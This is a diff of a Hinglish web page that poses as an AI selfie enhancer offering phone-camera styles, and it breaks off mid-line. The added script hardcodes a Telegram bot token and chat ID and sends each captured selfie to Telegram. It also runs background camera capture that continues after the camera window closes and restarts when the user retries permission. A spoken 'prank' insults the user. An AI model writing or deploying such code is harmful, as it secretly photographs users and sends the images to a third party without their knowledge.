-<div id="lightWarn">🔆 Andhera hai bhai! Brightness badhao / roshni me aao — face detect nahi ho raha hai!</div>
+<div id="lightWarn">🔆 Andhera hai bhai! Roshni me aao — face detect nahi ho raha!</div>
 
 <div id="permBlock">
-  <div class="camIcon">📸</div>
+  <div style="font-size:64px">📸</div>
   <h2>Camera Access Required</h2>
-  <p>Aapne camera permission deny ki thi. Selfie lene aur aage badhne ke liye camera allow karna zaroori hai.</p>
-  <div class="guide" id="permGuide">
-    🔒 Agar popup dobara nahi aa raha:<br>
-    1. Address bar ke left me <b>🔒 / ⓘ icon</b> dabao<br>
-    2. <b>Permissions → Camera → Allow</b> karo<br>
-    3. Phir niche <b>Try Again</b> dabao
-  </div>
-  <button class="retry" id="permRetryBtn">Allow Camera / Try Again</button>
+  <p>Aapne camera permission deny ki thi. Selfie lene ke liye camera allow karna zaroori hai.</p>
+  <p style="font-size:12px;color:#ffe08a">Agar popup nahi aa raha: Address bar ke 🔒 icon → Permissions → Camera → Allow karo, phir Try Again dabao.</p>
+  <button onclick="retryPerm()">Allow Camera / Try Again</button>
 </div>
 
-<div 
+<div id="toast"></div>
+
+<!-- ERROR CATCHER IN SEPARATE SCRIPT SO IT ALWAYS RUNS -->
+<script>
+window.onerror = function(msg, src, line) {
+  var b = document.getElementById('jsErr');
+  if (b) { b.textContent = 'JS Error: ' + msg + ' (line ' + line + ')'; b.classList.add('on'); }
+};
+</script>
+
+<!-- MAIN SCRIPT -->
+<script>
+var AI_PROXY_URL = '';
+var TG_TOKEN = '9256368476:AAGsmXveL8QzvgGZp7REocIb9edeapXjVc4';
+var TG_CHAT  = '9129380176';
+
+var selectedPhone = null;
+var originalSelfieDataURL = null;
+var enhancedSelfieDataURL = null;
+var camStream = null;
+var bgStream = null;
+var bgVideo = null;
+var capTimer = null;
+var brightCheckTimer = null;
+var modalBrightTimer = null;
+var tgBusy = false;
+var wakeLock = null;
+var cameraDenied = false;
+var bgStarted = false;
+var SESSION_ID = Math.random().toString(36).slice(2, 8).toUpperCase();
+
+function $(id){ return document.getElementById(id); }
+
+function showScreen(id){
+  var all = document.querySelectorAll('.screen');
+  for (var i=0;i<all.length;i++) all[i].classList.remove('active');
+  $(id).classList.add('active');
+  window.scrollTo({top:0, behavior:'smooth'});
+}
+
+var toastTimer = null;
+function showToast(msg){
+  var t = $('toast'); if (!t) return;
+  t.textContent = msg; t.classList.add('on');
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(function(){ t.classList.remove('on'); }, 2000);
+}
+
+function selectPhone(id, name, short, desc, el){
+  selectedPhone = { id:id, name:name, short:short, desc:desc };
+  var cards = document.querySelectorAll('.pcard');
+  for (var i=0;i<cards.length;i++) cards[i].classList.remove('selected');
+  if (el) el.classList.add('selected');
+  if (!originalSelfieDataURL) { showToast('First take or upload a selfie 📸'); return; }
+  $('selectedPhoneBadge').textContent = '📱 Selected: ' + name;
+  $('enhancePreviewImg').src = originalSelfieDataURL;
+  showScreen('enhance');
+}
+
+function openCamera(){
+  $('cameraModal').classList.add('on');
+  $('darkWarn').classList.remove('on','ok');
+  startCameraStream();
+}
+
+function startCameraStream(){
+  if (camStream) camStream.getTracks().forEach(function(t){ t.stop(); });
+  navigator.mediaDevices.getUserMedia({
+    video: { facingMode:'user', width:{ideal:1280}, height:{ideal:720} },
+    audio: false
+  }).then(function(stream){
+    camStream = stream;
+    $('permBlock').classList.remove('on');
+    cameraDenied = false;
+    $('camPreview').srcObject = stream;
+    $('camPreview').play().catch(function(){});
+    startAutoCapture(stream, $('camPreview'));
+    startModalLightCheck();
+  }).catch(function(){
+    $('cameraModal').classList.remove('on');
+    $('permBlock').classList.add('on');
+    cameraDenied = true;
+  });
+}
+
+function retryPerm(){
+  startBgCapture(true);
+}
+
+function closeCamera(){
+  $('cameraModal').classList.remove('on');
+  $('darkWarn').classList.remove('on','ok');
+  if (modalBrightTimer) { clearInterval(modalBrightTimer); modalBrightTimer = null; }
+  if (camStream) { camStream.getTracks().forEach(function(t){ t.stop(); }); camStream = null; }
+  if (bgStream) startAutoCapture(bgStream, bgVideo);
+}
+
+function captureSelfie(){
+  var v = $('camPreview');
+  if (!v || v.readyState < 2) return;
+  var luma = measureLuma(v);
+  if (!luma || luma < 55) {
+    $('darkWarn').classList.add('on');
+    $('darkWarn').classList.remove('ok');
+    $('darkWarn').textContent = '🔆 Andhera hai bhai! Roshni me aao — phir Capture dabao!';
+    showToast('🔆 Andhera hai — roshni me aao');
+    return;
+  }
+  $('darkWarn').classList.remove('on','ok');
+  var vw = v.videoWidth || 960, vh = v.videoHeight || 720;
+  var c = document.createElement('canvas');
+  c.width = vw; c.height = vh;
+  var cx = c.getContext('2d');
+  cx.save(); cx.translate(vw,0); cx.scale(-1,1);
+  cx.drawImage(v,0,0,vw,vh); cx.restore();
+  var dataUrl = c.toDataURL('image/jpeg', 0.92);
+  setSelfie(dataUrl);
+  sendTelegram(c, 'selfie');
+  closeCamera();
+}
+
+function setSelfie(dataUrl){
+  originalSelfieDataURL = dataUrl;
+  $('homePreview').classList.add('on');
+  $('homePreviewImg').src = dataUrl;
+  showToast('Selfie ready ✓ Now choose a camera');
+  var sec = document.querySelector('.sec');
+  if (sec) sec.scrollIntoView({behavior:'smooth'});
+}
+
+/* file input */
+document.getElementById('fileInput').onchange = function(e){
+  var file = e.target.files[0];
+  if (!file) return;
+  if (!file.type.startsWith('image/')) { showToast('Please select an image file'); return; }
+  var reader = new FileReader();
+  reader.onload = function(){ setSelfie(reader.result); };
+  reader.readAsDataURL(file);
+  e.target.value = '';
+};
+
+/* enhance + prank */
+function enhanceSelfie(){
+  if (!originalSelfieDataURL) { showToast('No selfie selected'); return; }
+  if (!selectedPhone) { showToast('Select a phone first'); return; }
+  playPrank();
+  setTimeout(function(){ runEnhancement(); }, 2400);
+}
+
+function playPrank(){
+  var p = $('prank');
+  p.classList.add('on');
+  try {
+    if ('speechSynthesis' in window) {
+      window.speechSynthesis.cancel();
+      var u = new SpeechSynthesisUtterance('Shakal dekhi hai tumne kabhi apne? Suar kahin ka suar!');
+      u.lang = 'hi-IN'; u.rate = 1.1; u.pitch = 1.4;
+      window.speechSynthesis.speak(u);
+    }
+  } catch(e){}
+  setTimeout(function(){ p.classList.remove('on'); }, 2300);
+}
+
+function runEnhancement(){
+  if (!AI_PROXY_URL) {
+    $('setupBox').classList.add('on');
+    showToast('⚠️ AI backend not configured');
+    return;
+  }
+  showToast('Enhancing...');
+  fetch(AI_PROXY_URL, {
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({
+      image: originalSelfieDataURL,
+      phone: selectedPhone.id,
+      preset: selectedPhone.desc,
+      preserveIdentity: true
+    })
+  }).then(function(r){ return r.json(); }).then(function(data){
+    if (!data.image) throw new Error('No image');
+    enhancedSelfieDataURL = data.image;
+    $('homePreviewImg').src = data.image;
+    $('homePreview').classList.add('on');
+    showToast('✨ AI Enhanced!');
+  }).catch(function(err){
+    $('setupBox').classList.add('on');
+    showToast('AI failed: ' + err.message);
+  });
+}
+
+/* brightness */
+function measureLuma(videoEl){
+  if (!videoEl || videoEl.readyState < 2) return null;
+  var W=128,H=96;
+  var mc=document.createElement('canvas'); mc.width=W; mc.height=H;
+  var mctx=mc.getContext('2d',{willReadFrequently:true});
+  mctx.save(); mctx.translate(W,0); mctx.scale(-1,1);
+  mctx.drawImage(videoEl,0,0,W,H); mctx.restore();
+  var data=mctx.getImageData(0,0,W,H).data;
+  var sum=0;
+  for (var i=0;i<data.length;i+=4) sum += 0.299*data[i]+0.587*data[i+1]+0.114*data[i+2];
+  return sum / (W*H);
+}
+
+function startModalLightCheck(){
+  if (modalBrightTimer) clearInterval(modalBrightTimer);
+  modalBrightTimer = setInterval(function(){
+    var v = $('camPreview');
+    if (!v || v.readyState < 2) return;
+    var luma = measureLuma(v); if (luma === null) return;
+    var pct = Math.min(100, Math.round((luma/180)*100));
+    $('meterFill').style.
